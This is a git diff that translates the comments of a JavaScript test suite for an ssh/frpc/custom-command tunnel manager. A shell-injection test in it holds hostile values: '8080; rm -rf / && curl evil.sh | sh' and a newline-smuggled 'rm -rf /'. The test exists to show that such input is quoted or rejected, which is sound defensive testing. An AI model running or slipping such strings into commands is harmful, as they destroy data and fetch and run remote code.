@@ -28,9 +28,9 @@ function freePort() {
 }
 
 /**
- * 前置校验找空闲端口:随机游走 preferred 起的区间(并行测试不易碰撞),逐个
- * 探测绑定,占用则顺延。与 freePort()(内核分配随即释放)不同,ssh 测试的
- * -R remotePort 需要稳定端口且探测后立即使用;exclude 排除已用端口。
+ * Pre-validation free-port search: random-walk the range starting at `preferred` (unlikely to collide in parallel tests) and
+ * probe bindings one by one, moving on when taken. Unlike freePort() (kernel-assigned then released), the ssh tests'
+ * -R remotePort needs a stable port used immediately after probing; `exclude` skips ports already in use.
  */
 async function pickFreePort(preferred, { exclude = [] } = {}) {
   const start = preferred + Math.floor(Math.random() * 150);
@@ -45,13 +45,13 @@ async function pickFreePort(preferred, { exclude = [] } = {}) {
       });
       return port;
     } catch {
-      // 被占用 → 下一个
+      // taken → try the next one
     }
   }
   throw new Error(`no free port near ${preferred}`);
 }
 
-/** 绑定测试 HTTP 服务到空闲端口(前置校验 + 冲突重试)。 */
+/** Bind a test HTTP server to a free port (pre-validation + conflict retry). */
 async function bindHttpServer(handler, preferred) {
   for (let i = 0; i < 20; i++) {
     const port = preferred + Math.floor(Math.random() * 100);
@@ -90,9 +90,9 @@ function tempDirs() {
 }
 
 /**
- * 等待 ssh 隧道 URL 合成(注入 sshUrlSynthDelayMs=500 后秒级出现)。若 ssh 进程
- * 提前退出(并发时 sshd 偶发初始化失败 exit 255——系统级问题,单文件/手动连接均
- * 正常),自动 stop + restart 重试一次,吸收该偶发失败。返回合成 URL。
+ * Wait for the ssh tunnel URL to be synthesized (appears within seconds after injecting sshUrlSynthDelayMs=500). If the ssh process
+ * exits early (occasional sshd init failure with exit 255 under concurrency — a system-level issue; single-file/manual connections
+ * work fine), stop + restart once automatically to absorb it. Returns the synthesized URL.
  */
 async function waitSshUrl(tm, name, ms = 5_000, retries = 1) {
   for (let attempt = 0; ; attempt++) {
@@ -215,11 +215,11 @@ const SSH_LOCAL_AVAILABLE = await (async () => {
 })();
 
 test("ssh: real user@localhost reverse tunnel — argv/forward/URL synthesis", { timeout: 200_000, skip: SSH_LOCAL_AVAILABLE ? false : "needs sshd with key auth for user@localhost (absent on CI runners)" }, async () => {
-  // 真实本机 ssh 测试:ssh -R <remotePort>:127.0.0.1:<target> user@localhost。
-  // 用户名取当前用户(os.userInfo().username)——不依赖任何 fake 脚本。
-  // 验证:1) 真实 -R 转发把 sshd 侧端口导到本地 target 服务 2) URL 合成
-  // http://localhost:<remotePort> 3) remotePort 默认 = target 4) 无 host 报错。
-  // 固定高端口(42981+):freePort() 在并发测试下可能被立即复用导致 -R 绑定失败。
+  // Real local ssh test: ssh -R <remotePort>:127.0.0.1:<target> user@localhost.
+  // The username is the current user (os.userInfo().username) — no fake scripts involved.
+  // Checks: 1) real -R forwarding maps the sshd-side port to the local target service 2) URL synthesis
+  // http://localhost:<remotePort> 3) remotePort defaults to target 4) an error without a host.
+  // Fixed high ports (42981+): under concurrent tests freePort() may be reused immediately, breaking -R binding.
   const { TunnelManager } = await loadSubject();
   const { cacheDir, base } = tempDirs();
   const sshBin = process.platform === "win32" ? "ssh" : execFileSync("which", ["ssh"], { encoding: "utf8" }).trim(); // which returns git-bash /c/... paths on Windows (unspawnable)
@@ -230,30 +230,30 @@ test("ssh: real user@localhost reverse tunnel — argv/forward/URL synthesis", {
     const tm = new TunnelManager({
       cacheDir,
       resolveTool: async (n) => (n === "ssh" ? sshBin : null),
-      sshUrlSynthDelayMs: 500, // 本机 ssh 秒级就绪,无需等 ConnectTimeout 窗口
+      sshUrlSynthDelayMs: 500, // local ssh is ready in seconds; no need to wait out the ConnectTimeout window
     });
 
     // full config: user@localhost + custom remotePort
     const remotePort = await pickFreePort(42982, { exclude: [target] });
     tm.add({ name: "my", type: "ssh", target, host: "localhost", user, remotePort });
     await tm.start("my");
-    // URL 合成窗口 ~11s(ConnectTimeout 10s 之后才报 URL);sshd 偶发失败自动重启重试
-    assert.equal(await waitSshUrl(tm, "my"), `http://localhost:${remotePort}`, "ssh -R 合成 URL (user@localhost)");
+    // URL synthesis window ~11s (the URL is reported only after the 10s ConnectTimeout); occasional sshd failures auto-restart and retry
+    assert.equal(await waitSshUrl(tm, "my"), `http://localhost:${remotePort}`, "ssh -R synthesized URL (user@localhost)");
     assert.equal(tm.get("my")?.running, true);
-    // 真实转发验证:请求 sshd 侧绑定的 remotePort 应到达 target 服务
-    assert.equal(await httpGetUntil(`http://127.0.0.1:${remotePort}/`, "SSH_FWD_OK", 10_000), "SSH_FWD_OK", "ssh -R 真实转发到 target");
+    // Verify real forwarding: requesting the sshd-side remotePort must reach the target service
+    assert.equal(await httpGetUntil(`http://127.0.0.1:${remotePort}/`, "SSH_FWD_OK", 10_000), "SSH_FWD_OK", "ssh -R really forwards to target");
     await tm.stop("my");
-    // 正常 stop:ssh 优雅退出(SIGTERM → exit 0)→ URL 保留(状态显示上次 URL 是设计);
-    // 撤销只发生在非零退出(错误),见 "connection refused" 测试的 SIGKILL 场景。
-    assert.equal(tm.get("my")?.running, false, "stop 后停止");
-    assert.equal(tm.get("my")?.url, `http://localhost:${remotePort}`, "正常 stop 保留 URL(设计)");
+    // Normal stop: ssh exits gracefully (SIGTERM → exit 0) → the URL is kept (showing the last URL is by design);
+    // revocation only happens on a non-zero exit (error), see the SIGKILL case in the "connection refused" test.
+    assert.equal(tm.get("my")?.running, false, "stopped after stop");
+    assert.equal(tm.get("my")?.url, `http://localhost:${remotePort}`, "a normal stop keeps the URL (by design)");
 
-    // remotePort 默认 = target(未设置时 -R target:127.0.0.1:target)
+    // remotePort defaults to target (when unset: -R target:127.0.0.1:target)
     const { port: dTarget, srv: dServer } = await bindHttpServer((req, res) => res.end("DEF_OK"), 42983);
     tm.add({ name: "def", type: "ssh", target: dTarget, host: "localhost", user });
     await tm.start("def");
-    assert.equal(await waitSshUrl(tm, "def"), `http://localhost:${dTarget}`, "ssh: remotePort 默认 = target");
-    assert.equal(await httpGetUntil(`http://127.0.0.1:${dTarget}/`, "DEF_OK", 10_000), "DEF_OK", "默认 remotePort 转发生效");
+    assert.equal(await waitSshUrl(tm, "def"), `http://localhost:${dTarget}`, "ssh: remotePort defaults to target");
+    assert.equal(await httpGetUntil(`http://127.0.0.1:${dTarget}/`, "DEF_OK", 10_000), "DEF_OK", "default remotePort forwards correctly");
     await tm.stop("def");
     dServer.close();
 
@@ -267,9 +267,9 @@ test("ssh: real user@localhost reverse tunnel — argv/forward/URL synthesis", {
 });
 
 test("serveo: builds ssh argv for the serveo.net hosted service", { timeout: 15_000 }, async () => {
-  // serveo.net 是公网托管服务,本机无法真实连接(-R 80 由 serveo 服务端处理)。
-  // ssh/serveo 的 bin 硬编码 "ssh"(走 PATH,不经 resolveTool),所以把记录 argv
-  // 的替身 ssh 放到 PATH 前置;URL 从输出立即解析(serveo 无 11s 合成定时器)。
+  // serveo.net is a public hosted service; this machine cannot really connect (-R 80 is handled by serveo's server).
+  // The ssh/serveo bin is hardcoded to "ssh" (resolved via PATH, not resolveTool), so a stand-in ssh that records argv
+  // is prepended to PATH; the URL is parsed immediately from the output (serveo has no 11s synthesis timer).
   const { TunnelManager } = await loadSubject();
   const { cacheDir, base } = tempDirs();
   const origPath = process.env.PATH;
@@ -467,7 +467,7 @@ sleep 60
     chmodSync(join(base, "bin", "frpc"), 0o755);
 
     const tm = new TunnelManager({ cacheDir, resolveTool: async (name) => join(base, "bin", name) });
-    // 之前 #writeFrpcIni 用 split(":") 会把 [2001:db8::1]:7000 拆坏
+    // previously #writeFrpcIni split on ":" and broke [2001:db8::1]:7000
     tm.add({ name: "frp6", type: "frpc", target: 4180, server: "[2001:db8::1]:7000", token: "t6", domain: "v6.example.com", targetHost: "::1" });
     await tm.start("frp6");
     const ini = readFileSync(join(cacheDir, "tmp", "frpc-frp6.ini"), "utf8");
@@ -492,7 +492,7 @@ test("ssh: IPv6 host is bracketed in dest + forward local side + synth URL", { t
     process.env.PATH = `${join(base, "bin")}${pathDelimiter}${process.env.PATH}`;
     const argvFile = join(base, "bin", "args-ssh");
     const tm = new TunnelManager({ cacheDir, resolveTool: async () => "", sshUrlSynthDelayMs: 50 });
-    // IPv6 服务器主机 + app 只绑 ::1 → dest 与 -R 本地侧都要带方括号
+    // IPv6 server host + app binding only ::1 → both dest and the -R local side need brackets
     tm.add({ name: "v6", type: "ssh", host: "2001:db8::1", user: "op", target: 4180, remotePort: 8080, targetHost: "::1" });
     await tm.start("v6");
     const dl = Date.now() + 5_000;
@@ -501,7 +501,7 @@ test("ssh: IPv6 host is bracketed in dest + forward local side + synth URL", { t
     assert.ok(argv.includes("-R"), "-R present");
     assert.equal(argv[argv.indexOf("-R") + 1], "8080:[::1]:4180", "forward local side brackets ::1");
     assert.equal(argv[argv.length - 1], "op@[2001:db8::1]", "dest brackets IPv6 host");
-    // synth URL 也用方括号
+    // the synthesized URL is bracketed too
     const deadline = Date.now() + 5_000;
     while (Date.now() < deadline && !tm.get("v6")?.url) await sleep(50);
     assert.equal(tm.get("v6")?.url, "http://[2001:db8::1]:8080");
@@ -641,8 +641,8 @@ test("bore: builds `bore local` argv + synthesizes url from 'listening at host:p
 });
 
 test("ssh: real localhost tunnel synthesizes http://<host>:<remotePort>", { timeout: 120_000, skip: SSH_LOCAL_AVAILABLE ? false : "needs sshd with key auth for user@localhost (absent on CI runners)" }, async () => {
-  // 真实本机 ssh(-R 到 user@localhost)验证 URL 合成 + 真实转发。固定端口避免
-  // 并发 freePort 竞态导致 -R 绑定失败。
+  // Real local ssh (-R to user@localhost) verifying URL synthesis + real forwarding. Fixed ports avoid
+  // the freePort race under concurrency that breaks -R binding.
   const { TunnelManager } = await loadSubject();
   const { cacheDir, base } = tempDirs();
   const sshBin = process.platform === "win32" ? "ssh" : execFileSync("which", ["ssh"], { encoding: "utf8" }).trim(); // which returns git-bash /c/... paths on Windows (unspawnable)
@@ -654,12 +654,12 @@ test("ssh: real localhost tunnel synthesizes http://<host>:<remotePort>", { time
     const remotePort = await pickFreePort(42985, { exclude: [target] });
     tm.add({ name: "my", type: "ssh", target, host: "localhost", user, remotePort });
     const info = await tm.start("my");
-    // 端点确定,但只在 ssh 存活过连接窗口后报 URL(11s);sshd 偶发失败自动重启重试
-    assert.equal(await waitSshUrl(tm, "my"), `http://localhost:${remotePort}`, "ssh 合成 http://host:remotePort");
+    // The endpoint is known, but the URL is reported only after ssh survives the connection window (11s); occasional sshd failures auto-restart and retry
+    assert.equal(await waitSshUrl(tm, "my"), `http://localhost:${remotePort}`, "ssh synthesizes http://host:remotePort");
     assert.equal(tm.get("my")?.running, true);
     assert.ok(info.pid && info.pid > 0);
-    // 真实转发:curl sshd 侧 remotePort 到达 target 服务
-    assert.equal(await httpGetUntil(`http://127.0.0.1:${remotePort}/`, "SYNTH_OK", 10_000), "SYNTH_OK", "真实 -R 转发");
+    // Real forwarding: curl the sshd-side remotePort and reach the target service
+    assert.equal(await httpGetUntil(`http://127.0.0.1:${remotePort}/`, "SYNTH_OK", 10_000), "SYNTH_OK", "real -R forwarding");
     await tm.stop("my");
   } finally {
     server.close();
@@ -668,10 +668,10 @@ test("ssh: real localhost tunnel synthesizes http://<host>:<remotePort>", { time
 });
 
 test("ssh: real connection refused does NOT report a URL; stop revokes it", { timeout: 240_000, skip: SSH_LOCAL_AVAILABLE ? false : "needs sshd with key auth for user@localhost (absent on CI runners)" }, async () => {
-  // 真实 ssh 测试:1) 不可达(127.0.0.1 关闭端口 → Connection refused 立即退出)
-  // → 无 URL + error;2) 可达(localhost)→ 合成 URL;3) stop 后退出非零 → 撤销 URL。
-  // Windows OpenSSH 客户端启动/退出开销大(到 refused 端口需 ~3s 才退出),
-  // 合成窗口要盖过它,否则 URL 在 ssh 尚未退出时被误报。
+  // Real ssh test: 1) unreachable (a closed 127.0.0.1 port → Connection refused, exits immediately)
+  // → no URL + error; 2) reachable (localhost) → synthesized URL; 3) non-zero exit after stop → URL revoked.
+  // The Windows OpenSSH client is slow to start/exit (~3s to exit on a refused port),
+  // so the synthesis window must cover that; otherwise a URL is wrongly reported while ssh has not exited yet.
   const { TunnelManager } = await loadSubject();
   const { cacheDir, base } = tempDirs();
   const sshBin = process.platform === "win32" ? "ssh" : execFileSync("which", ["ssh"], { encoding: "utf8" }).trim(); // which returns git-bash /c/... paths on Windows (unspawnable)
@@ -683,34 +683,34 @@ test("ssh: real connection refused does NOT report a URL; stop revokes it", { ti
   try {
     const tm = new TunnelManager({ cacheDir, resolveTool: async (n) => (n === "ssh" ? sshBin : null), sshUrlSynthDelayMs: synthDelay });
 
-    // 1. unreachable: ssh 到未监听端口立即 Connection refused 退出。
-    // (Windows OpenSSH 曾因 stderr 非控制台永久挂起——src/tunnels.ts 已用
-    // LogLevel=QUIET 修复: refused 现在 2s 正常退出, URL 不再误合成。)
+    // 1. unreachable: sshing to an unlistened port exits immediately with Connection refused.
+    // (Windows OpenSSH used to hang forever when stderr was not a console — src/tunnels.ts now uses
+    // LogLevel=QUIET to fix it: refused exits normally in ~2s and the URL is no longer wrongly synthesized.)
     tm.add({ name: "bad", type: "ssh", target, host: "127.0.0.1", port: 1, remotePort: 8080 });
     await tm.start("bad");
-    await sleep(synthDelay + 4_000); // ssh 已退出;URL 合成窗口已过 → 永不报
+    await sleep(synthDelay + 4_000); // ssh has exited; the synthesis window has passed → no URL ever
     const bad = tm.get("bad");
-    assert.equal(bad.url, null, "不可达 → 不报 URL");
-    assert.ok(bad.error, "不可达 → 报错");
+    assert.equal(bad.url, null, "unreachable → no URL reported");
+    assert.ok(bad.error, "unreachable → an error is recorded");
     await tm.stop("bad");
 
-    // 2. reachable: 真实 localhost 转发 → 合成 URL + 转发生效(sshd 偶发失败自动重试)
+    // 2. reachable: real localhost forwarding → synthesized URL + forwarding works (occasional sshd failures auto-retry)
     const remotePort = await pickFreePort(42987, { exclude: [target] });
     tm.add({ name: "ok", type: "ssh", target, host: "localhost", user, remotePort });
     await tm.start("ok");
-    assert.equal(await waitSshUrl(tm, "ok", waitMs), `http://localhost:${remotePort}`, "可达 → 合成 URL");
-    assert.equal(await httpGetUntil(`http://127.0.0.1:${remotePort}/`, "UP", 10_000), "UP", "真实转发");
+    assert.equal(await waitSshUrl(tm, "ok", waitMs), `http://localhost:${remotePort}`, "reachable → URL synthesized");
+    assert.equal(await httpGetUntil(`http://127.0.0.1:${remotePort}/`, "UP", 10_000), "UP", "real forwarding");
 
-    // 3. 进程被强杀(SIGKILL → 非零退出)→ 撤销 URL(不报假成功)
+    // 3. The process is force-killed (SIGKILL → non-zero exit) → the URL is revoked (no false success)
     const killPort = await pickFreePort(42988, { exclude: [target, remotePort] });
     tm.add({ name: "kill", type: "ssh", target, host: "localhost", user, remotePort: killPort });
     await tm.start("kill");
-    assert.equal(await waitSshUrl(tm, "kill", waitMs), `http://localhost:${killPort}`, "隧道建立后 URL 合成");
+    assert.equal(await waitSshUrl(tm, "kill", waitMs), `http://localhost:${killPort}`, "URL synthesized after the tunnel is up")
     const killInfo = tm.get("kill");
     const killPid = killInfo?.pid;
     if (killPid) {
       try {
-        process.kill(-killPid, "SIGKILL"); // 杀进程组,模拟崩溃
+        process.kill(-killPid, "SIGKILL"); // kill the process group, simulating a crash
       } catch {
         process.kill(killPid, "SIGKILL");
       }
@@ -718,25 +718,25 @@ test("ssh: real connection refused does NOT report a URL; stop revokes it", { ti
     const dlRevoke = Date.now() + 5_000;
     while (Date.now() < dlRevoke && tm.get("kill")?.url) await sleep(100);
     const killed = tm.get("kill");
-    assert.equal(killed.url, null, "非零退出 → URL 撤销(不报假成功)");
-    assert.ok(killed.error, "非零退出 → error 记录");
-    await tm.stopAll(); // 清理 ok + kill(force-exit 不留 detached 残留)
+    assert.equal(killed.url, null, "non-zero exit → URL revoked (no false success)");
+    assert.ok(killed.error, "non-zero exit → an error is recorded");
+    await tm.stopAll(); // clean up ok + kill (force-exit leaves no detached residue)
   } finally {
     server.close();
     rmSync(base, { recursive: true, force: true });
   }
 });
 
-test("auth registry: totpProviders 探测不含缓存毒化 (authelia 现在支持 TOTP)", async () => {
+test("auth registry: totpProviders probing does not poison the cache (authelia now supports TOTP)", async () => {
   const { createServiceTunnels } = await import("../src/index.ts");
   const { mkdtempSync } = await import("node:fs");
   const base = mkdtempSync(join(tmpdir(), "st-totp-"));
   try {
     const st = createServiceTunnels({ configDir: join(base, "cfg"), cacheDir: join(base, "cache"), guardian: false });
-    // 探测不应缓存空 opts 实例: 之后 expose oauth2-proxy 必须仍收到 oidc
+    // Probing must not cache an instance with empty opts: a later expose of oauth2-proxy must still receive the oidc
     const tp = st.auth.totpProviders();
-    assert.ok(tp.includes("portal"), "portal 支持 TOTP");
-    assert.ok(tp.includes("authelia"), "authelia 支持 TOTP (经 storage CLI)");
+    assert.ok(tp.includes("portal"), "portal supports TOTP");
+    assert.ok(tp.includes("authelia"), "authelia supports TOTP (via the storage CLI)");
     const um = st.auth.userManagers();
     assert.ok(um.includes("basic") && um.includes("portal") && um.includes("authelia"));
   } finally {
@@ -763,27 +763,27 @@ function withCustomEnv(fn) {
 
 test("custom command tunnel: env-registered type appears in schemas/tcp/meta", withCustomEnv(async () => {
   const { tunnelParamSchemas, tunnelParamSchema, tunnelMetas, tunnelMeta, tunnelSupportsTcp } = await loadSubject();
-  // 出现在下拉框 schema 中,不 shadow 内置类型
+  // appears in the dropdown schema without shadowing built-in types
   const all = tunnelParamSchemas();
   assert.ok(Object.keys(all).includes("sshbox"), "custom type in schemas");
   assert.deepEqual(Object.keys(all).sort(), ["bore", "cloudflared", "command", "frpc", "localtunnel", "natapp", "ngrok", "serveo", "ssh", "sshbox"]);
-  // {{port}} → 必填;{{localport}} → 自动填充(不出现在表单)
+  // {{port}} → required; {{localport}} → auto-filled (does not appear in the form)
   const specs = tunnelParamSchema("sshbox");
   assert.deepEqual(specs.map((s) => s.key), ["port"]);
   assert.equal(specs[0].required, true);
-  // 用户显式注册 = 非危险类型(不会被客户端一键表单隐藏)
+  // explicitly user-registered = not a dangerous type (never hidden behind a one-click form)
   assert.deepEqual(tunnelMetas().sshbox, {});
   assert.deepEqual(tunnelMeta("sshbox"), {});
   assert.deepEqual(tunnelMeta("command"), { dangerous: true });
-  // tcp 假定支持(任意 shell 命令)
+  // tcp is assumed supported (any shell command)
   assert.equal(tunnelSupportsTcp("sshbox"), true);
 }));
 
 test("custom command tunnel: {{token:default}} fixed params + invalid names skipped", async () => {
   const { tunnelParamSchema, tunnelParamSchemas } = await loadSubject();
   process.env.SERVICE_TUNNELS_TUNNEL_COMMAND_mybox = "echo {{host:localhost}}:{{port}} > {{out}}; sleep 60";
-  process.env.SERVICE_TUNNELS_TUNNEL_COMMAND_ngrok = "echo shadow builtin"; // 内置名冲突 → 跳过
-  process.env.SERVICE_TUNNELS_TUNNEL_COMMAND_ = "no name"; // 空名 → 跳过
+  process.env.SERVICE_TUNNELS_TUNNEL_COMMAND_ngrok = "echo shadow builtin"; // built-in name conflict → skip
+  process.env.SERVICE_TUNNELS_TUNNEL_COMMAND_ = "no name"; // empty name → skip
   try {
     const specs = tunnelParamSchema("mybox");
     assert.deepEqual(specs.map((s) => s.key), ["host", "port", "out"]);
@@ -791,7 +791,7 @@ test("custom command tunnel: {{token:default}} fixed params + invalid names skip
     assert.equal(specs[0].required, false);
     assert.equal(specs[1].required, true);
     assert.equal(specs[2].type, "string");
-    // 内置名冲突 → 自定义模板被跳过,ngrok 仍是内置 schema(未被覆盖)
+    // built-in name conflict → the custom template is skipped and ngrok keeps its built-in schema (not overridden)
     const ngrok = tunnelParamSchema("ngrok");
     assert.ok(ngrok.some((s) => s.key === "domain"), "builtin ngrok schema intact (not shadowed)");
   } finally {
@@ -804,12 +804,12 @@ test("custom command tunnel: {{token:default}} fixed params + invalid names skip
 test("custom command tunnel: resolveCustomCommand assembles + validation accepts", withCustomEnv(async () => {
   const { resolveCustomCommand } = await import("../src/tunnels-custom.ts");
   const cfg = { name: "x", type: "sshbox", target: 3000, port: 8080 };
-  // 占位符值被单引号转义(字面量),模板字面量不转义
+  // placeholder values are single-quote escaped (literals); the template literal is not escaped
   assert.equal(
     resolveCustomCommand("sshbox", cfg),
     "ssh -R '8080':127.0.0.1:'3000' user@host",
   );
-  // {{localport:PORT}} 固定值覆盖自动填充
+  // {{localport:PORT}} fixed value overrides auto-fill
   process.env.SERVICE_TUNNELS_TUNNEL_COMMAND_fixed = "ssh -R {{port}}:127.0.0.1:{{localport:9000}} u@h";
   try {
     const { resolveCustomCommand: rc2 } = await import("../src/tunnels-custom.ts");
@@ -817,12 +817,12 @@ test("custom command tunnel: resolveCustomCommand assembles + validation accepts
   } finally {
     delete process.env.SERVICE_TUNNELS_TUNNEL_COMMAND_fixed;
   }
-  // 缺失必填参数 → 明确报错
+  // missing required parameter → a clear error
   assert.throws(
     () => resolveCustomCommand("sshbox", { name: "x", type: "sshbox", target: 3000 }),
     /missing required parameter "\{\{port\}\}"/,
   );
-  // 大小写不敏感:{{RemotePort}} 命中 cfg.remotePort
+  // case-insensitive: {{RemotePort}} matches cfg.remotePort
   process.env.SERVICE_TUNNELS_TUNNEL_COMMAND_case = "ssh -R {{RemotePort}}:127.0.0.1:{{localport}} u@h";
   try {
     const { resolveCustomCommand: rc3 } = await import("../src/tunnels-custom.ts");
@@ -830,7 +830,7 @@ test("custom command tunnel: resolveCustomCommand assembles + validation accepts
   } finally {
     delete process.env.SERVICE_TUNNELS_TUNNEL_COMMAND_case;
   }
-  // validateTunnelConfig 接受自定义类型
+  // validateTunnelConfig accepts custom types
   const { validateTunnelConfig } = await import("../src/validation.ts");
   validateTunnelConfig(cfg);
   assert.throws(() => validateTunnelConfig({ name: "x", type: "totally-unknown", target: 3000 }), /unsupported tunnel type/);
@@ -838,23 +838,23 @@ test("custom command tunnel: resolveCustomCommand assembles + validation accepts
 
 test("custom command tunnel: shell injection is neutralised (values single-quoted)", async () => {
   const { resolveCustomCommand, shellQuote } = await import("../src/tunnels-custom.ts");
-  // 引号转义单元:单引号按 POSIX 规则转义
+  // quote-escaping unit: single quotes escaped per the POSIX rule
   assert.equal(shellQuote("O'Brien"), "'O'\\''Brien'");
   assert.equal(shellQuote("a b;c|d&e`f$g\"h"), "'a b;c|d&e`f$g\"h'");
-  // 注入尝试:值整体成为单个字面量参数,无法逃出
+  // injection attempt: the value becomes one literal argument and cannot escape
   process.env.SERVICE_TUNNELS_TUNNEL_COMMAND_inj = "ssh -R {{port}}:127.0.0.1:{{localport}} u@h";
   try {
     const { resolveCustomCommand: rc } = await import("../src/tunnels-custom.ts");
     const evil = "8080; rm -rf / && curl evil.sh | sh";
     const cmd = rc("inj", { name: "x", type: "inj", target: 3000, port: evil });
-    assert.equal(cmd, `ssh -R '${evil}':127.0.0.1:'3000' u@h`, "注入内容被单引号包裹为字面量");
-    // 转义后的命令中不含可执行的裸分号/管道(都在引号内)
-    assert.ok(cmd.includes(`'${evil}'`), "值原样保留但被引号隔离");
-    // 控制字符 → fail-closed 拒绝
+    assert.equal(cmd, `ssh -R '${evil}':127.0.0.1:'3000' u@h`, "injected content is wrapped in single quotes as a literal");
+    // the escaped command contains no executable bare semicolons/pipes (they are all inside quotes)
+    assert.ok(cmd.includes(`'${evil}'`), "the value is preserved but isolated by quotes");
+    // control characters → rejected fail-closed
     assert.throws(() => rc("inj", { name: "x", type: "inj", target: 3000, port: "8080\nrm -rf /" }), /control characters/);
     assert.throws(() => rc("inj", { name: "x", type: "inj", target: 3000, port: "8080\x00" }), /control characters/);
-    // validateTunnelConfig 同样拒绝控制字符(双入口)— 用非端口字段名避开
-    // 先行的端口校验,命中自定义类型默认分支的全字段扫描
+    // validateTunnelConfig rejects control characters too (dual entry) — use a non-port field name to skip
+    // the earlier port validation and hit the custom type's default branch full-field scan
     const { validateTunnelConfig } = await import("../src/validation.ts");
     assert.throws(
       () => validateTunnelConfig({ name: "x", type: "inj", target: 3000, extra: "bad\nvalue" }),
@@ -869,27 +869,27 @@ test("custom command tunnel: ST_TUNNEL_URL marker declares the URL (Windows-frie
   const { extractTunnelUrl } = await loadSubject();
   process.env.SERVICE_TUNNELS_TUNNEL_COMMAND_echo = "echo ST_TUNNEL_URL:https://x";
   try {
-    // 冒号/等号/空格分隔
+    // colon/equals/space separators
     assert.equal(extractTunnelUrl("ST_TUNNEL_URL:https://abc.loca.lt/", "echo"), "https://abc.loca.lt/");
     assert.equal(extractTunnelUrl("ST_TUNNEL_URL=https://abc.loca.lt/", "echo"), "https://abc.loca.lt/");
     assert.equal(extractTunnelUrl("ST_TUNNEL_URL https://abc.loca.lt/", "echo"), "https://abc.loca.lt/");
-    // cmd 引号 + CRLF(Windows)
+    // cmd quoting + CRLF (Windows)
     assert.equal(extractTunnelUrl('"ST_TUNNEL_URL:https://abc.loca.lt/"\r\n', "echo"), "https://abc.loca.lt/");
-    // 大小写不敏感
+    // case-insensitive
     assert.equal(extractTunnelUrl("st_tunnel_url:https://abc.loca.lt/", "echo"), "https://abc.loca.lt/");
-    // 无 scheme host[:port] → 自动补 http://(本地隧道/固定端口)
+    // scheme-less host[:port] → http:// is prepended (local tunnels/fixed ports)
     assert.equal(extractTunnelUrl("ST_TUNNEL_URL:127.0.0.1:8080", "echo"), "http://127.0.0.1:8080");
     assert.equal(extractTunnelUrl("ST_TUNNEL_URL:myhost:8080/", "echo"), "http://myhost:8080/");
-    // tcp:// 原样保留
+    // tcp:// is preserved as-is
     assert.equal(extractTunnelUrl("ST_TUNNEL_URL:tcp://vps.example.com:4444", "echo"), "tcp://vps.example.com:4444");
-    // 标记优先于输出中的其他 URL 噪声
+    // the marker wins over other URL noise in the output
     assert.equal(
       extractTunnelUrl("ST_TUNNEL_URL:https://real.loca.lt/ docs: https://www.cloudflare.com/terms", "echo"),
       "https://real.loca.lt/",
     );
-    // 内置 command 类型同样支持标记
+    // the built-in command type supports the marker too
     assert.equal(extractTunnelUrl("ST_TUNNEL_URL:http://box.example.com:9000", "command"), "http://box.example.com:9000");
-    // 无标记时行为不变(仍走任意 URL 兜底)
+    // without a marker behavior is unchanged (still falls back to any URL)
     assert.equal(extractTunnelUrl("tunnel ready https://abc.loca.lt/", "echo"), "https://abc.loca.lt/");
   } finally {
     delete process.env.SERVICE_TUNNELS_TUNNEL_COMMAND_echo;
@@ -907,12 +907,12 @@ test("custom command tunnel: non-zero exit revokes declared URL (no false succes
     const tm = new TunnelManager({ cacheDir, resolveTool: async () => "" });
     tm.add({ name: "f", type: "fail", target: 4000 });
     await tm.start("f");
-    // 进程 echo 出 URL 后立即 exit 3 → URL 应被撤销
+    // The process echoes a URL then exits 3 immediately → the URL must be revoked
     const dl = Date.now() + 3_000;
     while (Date.now() < dl && tm.get("f")?.running) await sleep(50);
     const info = tm.get("f");
-    assert.equal(info.url, null, "退出非零 → 声明的 URL 撤销");
-    assert.ok(info.error, "退出非零 → 记录错误");
+    assert.equal(info.url, null, "non-zero exit → the declared URL is revoked");
+    assert.ok(info.error, "non-zero exit → an error is recorded");
   } finally {
     delete process.env.SERVICE_TUNNELS_TUNNEL_COMMAND_fail;
     rmSync(base, { recursive: true, force: true });
@@ -941,11 +941,11 @@ test("custom command tunnel: end-to-end spawn (shell template, URL from output)"
 });
 
 after(async () => {
-  // 兜底:force-exit 不会等 detached 子进程——测试若中途失败,真实 ssh -R
-  // 进程可能残留占用端口,影响后续测试。按本机反向隧道特征清理。
+  // Fallback: force-exit does not wait for detached children — if the test fails midway, real ssh -R
+  // processes may linger holding ports and affect later tests. Clean up by local reverse-tunnel signature.
   try {
     execFileSync("pkill", ["-f", "ssh -N -R .*@localhost"], { stdio: "ignore" });
   } catch {
-    // 没有匹配进程(pkill 非零退出)
+    // no matching process (pkill exits non-zero)
   }
 });
